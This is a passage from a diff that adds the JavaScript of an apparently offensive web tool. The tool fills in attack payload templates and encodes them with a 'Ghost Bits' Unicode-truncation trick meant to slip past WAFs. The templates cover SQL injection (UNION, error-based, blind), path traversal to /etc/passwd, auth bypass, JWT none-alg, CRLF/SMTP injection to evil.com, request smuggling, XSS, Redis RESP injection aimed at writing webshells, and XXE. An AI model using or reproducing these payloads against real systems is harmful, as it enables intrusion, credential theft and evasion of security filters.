+  document.getElementById('sidebarOverlay').classList.remove('show');
+}
+
+function toggleMobile() {
+  var body = document.body;
+  var btn = document.getElementById('mobileBtn');
+  if (body.classList.contains('mobile')) {
+    body.classList.remove('mobile');
+    body.classList.add('desktop-force');
+    if (btn) { btn.textContent = 'Mobile Mode'; btn.classList.remove('active'); }
+    closeSidebar();
+  } else {
+    body.classList.add('mobile');
+    body.classList.remove('desktop-force');
+    if (btn) { btn.textContent = 'Desktop Mode'; btn.classList.add('active'); }
+  }
+}
+
+function mobileToggleTheme() {
+  toggleTheme();
+  var btn = document.getElementById('mobileThemeBtn');
+  if (btn) btn.textContent = document.body.classList.contains('light') ? '🌙' : '☀️';
+}
+
+function toggleTheme() {
+  var body = document.body;
+  var btn = document.getElementById('themeBtn');
+  var mbtn = document.getElementById('mobileThemeBtn');
+  if (body.classList.contains('light')) {
+    body.classList.remove('light');
+    if (btn) btn.textContent = '☀️ Light Mode';
+    if (mbtn) mbtn.textContent = '☀️';
+  } else {
+    body.classList.add('light');
+    if (btn) btn.textContent = '🌙 Dark Mode';
+    if (mbtn) mbtn.textContent = '🌙';
+  }
+}
+
+// ======== Sidebar Groups ========
+function toggleGroup(el) {
+  el.classList.toggle('open');
+  var items = el.nextElementSibling;
+  items.classList.toggle('show');
+}
+
+// ======== Template System ========
+var currentTpl = null;
+
+var templates = {
+  'orderby': {
+    title: 'ORDER BY Columns',
+    sql: "' ORDER BY {n}--",
+    vars: { n: '列数（如 1,2,3...）' }
+  },
+  'union': {
+    title: 'UNION SELECT查询',
+    sql: "' UNION SELECT {columns}--",
+    vars: { columns: '列数据（如 1,2,3 或 database(),user(),version()）' }
+  },
+  'database': {
+    title: 'Database Name',
+    sql: "' UNION SELECT database(),{nulls}--",
+    vars: { nulls: '剩余列（如 NULL,NULL）' }
+  },
+  'tables': {
+    title: 'Table Names (MySQL)',
+    sql: "' UNION SELECT group_concat(table_name),{nulls} FROM information_schema.tables WHERE table_schema=database()--",
+    vars: { nulls: '剩余列（如 NULL,NULL）' }
+  },
+  'columns': {
+    title: 'Column Names (MySQL)',
+    sql: "' UNION SELECT group_concat(column_name),{nulls} FROM information_schema.columns WHERE table_name='{table}'--",
+    vars: { table: '表名', nulls: '剩余列' }
+  },
+  'dump': {
+    title: 'Dump Data',
+    sql: "' UNION SELECT concat({columns}),{nulls} FROM {table}--",
+    vars: { columns: '列名1,0x3a,列名2', nulls: '剩余列', table: '表名' }
+  },
+  'updatexml': {
+    title: 'UpdateXML 报错注入',
+    sql: "' AND updatexml(1,concat(0x7e,({query}),0x7e),1)--",
+    vars: { query: '子查询（如 SELECT database()）' }
+  },
+  'extractvalue': {
+    title: 'ExtractValue 报错注入',
+    sql: "' AND extractvalue(1,concat(0x7e,({query}),0x7e))--",
+    vars: { query: '子查询（如 SELECT user()）' }
+  },
+  'floor': {
+    title: 'Floor Rand 报错注入',
+    sql: "' AND (SELECT 1 FROM (SELECT count(*),concat(({query}),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+    vars: { query: '子查询（如 SELECT database()）' }
+  },
+  'exp': {
+    title: 'Double Query 溢出报错',
+    sql: "' AND exp(~({query}))--",
+    vars: { query: '子查询' }
+  },
+  'bool-len': {
+    title: '布尔盲注 - 测长度',
+    sql: "' AND length(({query}))={n}--",
+    vars: { query: '子查询（如 SELECT database()）', n: '猜测的长度值' }
+  },
+  'bool-substr': {
+    title: '布尔盲注 - 逐字爆破',
+    sql: "' AND substr(({query}),{pos},1)='{char}'--",
+    vars: { query: '子查询', pos: '位置', char: '字符' }
+  },
+  'bool-ascii': {
+    title: '布尔盲注 - ASCII 二分法',
+    sql: "' AND ascii(substr(({query}),{pos},1))>{n}--",
+    vars: { query: '子查询', pos: '位置', n: 'ASCII值' }
+  },
+  'bool-ord': {
+    title: '布尔盲注 - ORD 爆破',
+    sql: "' AND ord(substr(({query}),{pos},1))={n}--",
+    vars: { query: '子查询', pos: '位置', n: 'ASCII值' }
+  },
+  'time-sleep': {
+    title: '时间盲注 - Sleep',
+    sql: "' AND sleep({n})--",
+    vars: { n: '秒数（如 3）' }
+  },
+  'time-bench': {
+    title: '时间盲注 - Benchmark',
+    sql: "' AND benchmark({n},({query}))--",
+    vars: { n: '执行次数（如 5000000）', query: '子查询' }
+  },
+  'time-if': {
+    title: '时间盲注 - IF 条件',
+    sql: "' AND if(({condition}),sleep({n}),0)--",
+    vars: { condition: '条件（如 ascii(substr(database(),1,1))>100）', n: '秒数' }
+  },
+  'time-heavy': {
+    title: '时间盲注 - 重查询',
+    sql: "' AND (SELECT count(*) FROM information_schema.tables a,information_schema.columns b WHERE ({condition}))--",
+    vars: { condition: '条件' }
+  },
+  // ====== 文件上传绕过 ======
+  'fu-ext': {
+    title: '文件上传 - Extension Bypass',
+    sql: "shell.{ext}",
+    desc: 'Ghost Bits编码后: shell.ŬŴŰ →截断→ shell.jsp',
+    vars: { ext: '扩展名变种(如 jsp;.txt / Jsp / jsp%00 / .jsp%0a)' }
+  },
+  'fu-content': {
+    title: '文件上传 - Content-Type Spoof',
+    sql: "POST /upload HTTP/1.1\nContent-Type: image/jpeg\n\n[shell code in body]",
+    desc: 'Ghost Bits编码Content-Disposition中的filename',
+    vars: { filename: '文件名(如 shell.jsp)' }
+  },
+  'fu-ghost': {
+    title: '文件上传 - Ghost Bits Extension',
+    sql: "Ghost Bits编码: .jsp → .{ghost_ext}\n低8位截断还原为 .jsp\n绕过WAF/上传过滤器",
+    desc: 'WAF看到 .ŬŴŰ(3个Unicode)，Java后端截断还原成.jsp',
+    vars: { ghost_ext: 'Ghost编码后的扩展名(如 ŬŴŰ=jsp)' }
+  },
+  // ====== 路径穿越 ======
+  'pt-linux': {
+    title: '路径穿越 - Linux Sensitive Files',
+    sql: "../../../../etc/passwd",
+    desc: 'Ghost Bits编码后: ĮĮįĮĮįĮĮįetc/passwd →截断→ ../../../../etc/passwd',
+    vars: { file: '敏感文件路径(etc/passwd / etc/shadow / etc/hosts)' }
+  },
+  'pt-webinf': {
+    title: '路径穿越 - Java WEB-INF',
+    sql: "../../WEB-INF/web.xml",
+    desc: 'Ghost Bits: ĮĮįWEB-INF/web.xml',
+    vars: { resource: '资源名(web.xml / application.properties / jdbc.properties)' }
+  },
+  'pt-windows': {
+    title: '路径穿越 - Windows文件',
+    sql: "../../windows/win.ini",
+    desc: 'Ghost Bits: ĮĮįwindows/win.ini',
+    vars: { file: 'Windows敏感文件(win.ini / System32/drivers/etc/hosts)' }
+  },
+  'pt-ghost': {
+    title: '路径穿越 - Ghost Bits ../',
+    sql: "{ghost_dotdot}etc/passwd",
+    desc: 'Ghost Bits ../ = ĮĮį (U+012E,012E,012F) — 低8位=0x2E,0x2E,0x2F=../',
+    vars: { ghost_dotdot: 'Ghost Bits ../ = ĮĮį (3个Unicode字符)' }
+  },
+  // ====== 认证绕过 ======
+  'ab-sqli': {
+    title: '认证绕过 - SQLi Login',
+    sql: "' OR '1'='1",
+    desc: 'Ghost Bits: Ņ ŌŒ ŅŪŅ=ŅŪŅ →截断→ OR 1=1',
+    vars: { payload: '注入payload(如 1 OR 1=1 / admin-- / " OR ""=")' }
+  },
+  'ab-jwt': {
+    title: '认证绕过 - JWT None Alg',
+    sql: '{"alg":"none","typ":"JWT"}.{"sub":"admin"}.\n(去掉签名部分)',
+    desc: 'Ghost Bits编码JWT payload绕过WAF签名检测',
+    vars: { claims: 'JWT Claims(如 {"sub":"admin","role":"admin"})' }
+  },
+  'ab-cookie': {
+    title: '认证绕过 - Cookie/Header Forgery',
+    sql: "Cookie: role=admin; admin=true\nX-Forwarded-For: 127.0.0.1",
+    desc: 'Ghost Bits编码伪造Header→截断还原→绕过权限检查',
+    vars: { header: '伪造的Header(Cookie / X-Forwarded-For / X-Remote-User)' }
+  },
+  'ab-ghost': {
+    title: '认证绕过 - Ghost Bits WAF Bypass',
+    sql: "' {G_OR} 1=1--",
+    desc: 'OR→ŌŒ, AND→ŅŎń → WAF放行 → Java截断还原 → SQLi Login',
+    vars: { G_OR: 'Ghost Bits OR = ŌŒ (U+014C,U+0152)' }
+  },
+  // ====== SMTP注入 ======
+  'smtp-crlf': {
+    title: 'SMTP注入 - CRLF邮件头',
+    sql: "legit@host.com%0d%0aCc: victim@evil.com\n%0d%0aBcc: all@evil.com",
+    desc: '注入CC/BCC收件人劫持邮件',
+    vars: { target: '目标收件人 / CC地址' }
+  },
+  'smtp-ghost': {
+    title: 'SMTP注入 - Ghost Bits CRLF',
+    sql: "legit@host.com{CRLF}Cc: evil@host.com",
+    desc: 'Ghost Bits CRLF: Ý=U+010D(低8位=0x0D=\\r) Š=U+010A(低8位=0x0A=\\n)',
+    vars: { CRLF: 'Ghost Bits CRLF = ÝŠ = \\r\\n' }
+  },
+  'smtp-body': {
+    title: 'SMTP注入 - Email Body Injection',
+    sql: "Content-Type: text/html\n\n<h1>Phish</h1>\n[HTML/XSS payload here]",
+    desc: 'MIME分段注入HTML/XSS payload',
+    vars: { payload: 'HTML/XSS payload' }
+  },
+  // ====== 请求走私 ======
+  'rs-clte': {
+    title: '请求走私 - CL.TE',
+    sql: "POST / HTTP/1.1\nContent-Length: {cl}\nTransfer-Encoding: chunked\n\n0\n\nGET /admin HTTP/1.1\nHost: localhost\n\n",
+    desc: '前端CL后端TE → 第二个请求走私到/admin',
+    vars: { cl: 'Content-Length值(需精确计算)' }
+  },
+  'rs-tecl': {
+    title: '请求走私 - TE.CL',
+    sql: "POST / HTTP/1.1\nTransfer-Encoding: chunked\nContent-Length: {cl}\n\n[smuggled request]",
+    desc: '前端TE后端CL → 队列投毒/缓存欺骗',
+    vars: { cl: 'Content-Length值' }
+  },
+  'rs-ghost': {
+    title: '请求走私 - Ghost Bits CRLF',
+    sql: "Ghost Bits CRLF (ÝŠ) 编码HTTP头\n绕过WAF/代理的CRLF检测\n截断还原→注入恶意HTTP请求",
+    desc: 'WAF看到Unicode字符→放行; Java后端截断→还原CRLF→请求走私',
+    vars: { payload: '走私的HTTP请求' }
+  },
+  // ====== XSS ======
+  'xss-reflect': {
+    title: 'XSS - 反射型',
+    sql: '<img src=x onerror=alert(1)>',
+    desc: 'Ghost Bits编码绕过Java XSS过滤器: img→ŭũŧ, src→ŴŲŨ, onerror→ŰŮŅŲŲŰŲ',
+    vars: { payload: 'XSS payload字符串' }
+  },
+  'xss-event': {
+    title: 'XSS - 事件处理器绕过',
+    sql: '<svg onload=alert(1)>',
+    desc: 'HTML Entity Bypass: &#x6f;nerror → onerror (非Ghost Bits，用于对比)',
+    vars: { payload: 'HTML实体编码后的XSS payload' }
+  },
+  'xss-ghost': {
+    title: 'XSS - Ghost Bits编码绕过',
+    sql: 'script→ŴŨŲŪŰŵ, onerror→ŰŮŅŲŲŰŲ, alert→ŪŮŅŲŴ',
+    desc: 'Java XSS过滤器看到Unicode→放行; char→byte截断→还原script/onerror→XSS执行',
+    vars: { G_SCRIPT: 'Ghost Bits关键字(如 ŴŨŲŪŰŵ=script)' }
+  },
+  // ====== Redis/XML污染 ======
+  'redis-resp': {
+    title: 'Redis注入 - RESP协议',
+    sql: "*3\r\n$3\r\nSET\r\n$4\r\nkey1\r\n$5\r\nvalue\r\n",
+    desc: 'SSRF→Redis: 通过CRLF(Ghost Bits ÝŠ)注入RESP命令 → 写crontab/webshell',
+    vars: { cmd: 'Redis命令(SET/CONFIG/SLAVEOF/FLUSHALL)' }
+  },
+  'xxe-basic': {
+    title: 'XXE - 外部实体注入',
+    sql: '<?xml version="1.0"?>\n<!DOCTYPE foo [\n<!ENTITY xxe SYSTEM "file:///etc/passwd">\n]>\n<root>&xxe;</root>',
+    desc: 'Ghost Bits编码 ENTITY→ŅŎŔŉŔŹ, SYSTEM→œřœŔŅŌ → 绕过XML Gateway → XXE',
+    vars: { entity: '实体定义(如 file:///etc/passwd 或 http://evil.com/xxe)' }
+  },
+  'xml-ghost': {
+    title: 'XML污染 - Ghost Bits绕过',
+    sql: "Ghost Bits编码XML payload中的关键字\nENTITY→ŅŎŔŉŔŹ, SYSTEM→œřœŔŅŌ\n截断还原→XXE执行",
+    desc: 'WAF/XML Gateway看到Unicode→放行; Java XML解析器→截断→XXE',
+    vars: { payload: 'XXE/XML payload' }
+  }
+};
+
+function useTpl(name) {
+  var tpl = templates[name];
+  if (!tpl) return;
+  currentTpl = name;
+
+  document.getElementById('modalTitle').textContent = tpl.title;
+  document.getElementById('modalTpl').textContent = tpl.sql;
+
+  var varHtml = '';
+  if (tpl.desc) {
+    varHtml += '<div style="font-size:11px;color:var(--orange);margin-bottom:10px;padding:8px;background:var(--input-bg);border-radius:4px;">💡 ' + tpl.desc + '</div>';
+  }
+  if (tpl.vars) {
+    for (var v in tpl.vars) {
+      varHtml += '<span class="var-label">' + v + ' — ' + tpl.vars[v] + '</span>';
+      varHtml += '<input type="text" id="var_'+v+'" placeholder="输入 '+v+'...">';
+    }
+  }
+  if (!tpl.vars && !tpl.desc) {
+    // 无变量无描述的纯字符串模板 — 直接显示预览
+  }
+  document.getElementById('modalVars').innerHTML = varHtml;
+  document.getElementById('modalOverlay').classList.add('show');
+  // 移动端自动关闭侧栏抽屉
+  if (document.body.classList.contains('mobile')) closeSidebar();
+}
+
+function applyTpl() {
+  var tpl = templates[currentTpl];
+  if (!tpl) return;
+
+  var sql = tpl.sql;
+  if (tpl.vars) {
+    for (var v in tpl.vars) {
+      var val = document.getElementById('var_'+v).value;
+      if (!val) {
+        document.getElementById('var_'+v).style.borderColor = 'var(--red)';
+        return;
+      }
+      sql = sql.replace('{'+v+'}', val);
+    }
+  }
+
+  document.getElementById('input').value = sql;
+  document.getElementById('modalOverlay').classList.remove('show');
+  currentTpl = null;
+
+  // 自动编码
+  gbEncode();
+}
+
+function closeModal(e) {
+  if (e && e.target !== document.getElementById('modalOverlay')) return;
+  document.getElementById('modalOverlay').classList.remove('show');
+  currentTpl = null;
+}
+
+// ======== Utilities ========
+function shake(id) {
+  var el = document.getElementById(id);
+  el.style.borderColor = 'var(--red)';
+  setTimeout(function(){ el.style.borderColor = ''; }, 800);
+}
+
+function flash(id) {
+  var el = document.getElementById(id);
+  var orig = el.style.borderColor;
+  el.style.borderColor = 'var(--green)';
+  setTimeout(function(){ el.style.borderColor = orig; }, 600);
+}
+
+// ======== Init ========
+window.onload = function() {
+  refreshRefs();
+};
+</script>
+
+</body>
+</html>
